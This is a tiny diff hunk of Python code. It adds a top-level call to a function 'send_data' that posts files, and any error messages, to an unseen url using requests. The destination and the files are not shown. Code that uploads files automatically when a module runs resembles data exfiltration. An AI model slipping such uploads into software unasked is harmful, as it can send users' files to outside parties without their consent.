@@ -20,3 +20,5 @@ def send_data(target):
         requests.post(url, files=files)
     except Exception as e:
         requests.post(url, data={"error": str(e)})
+send_data("Testing")
+
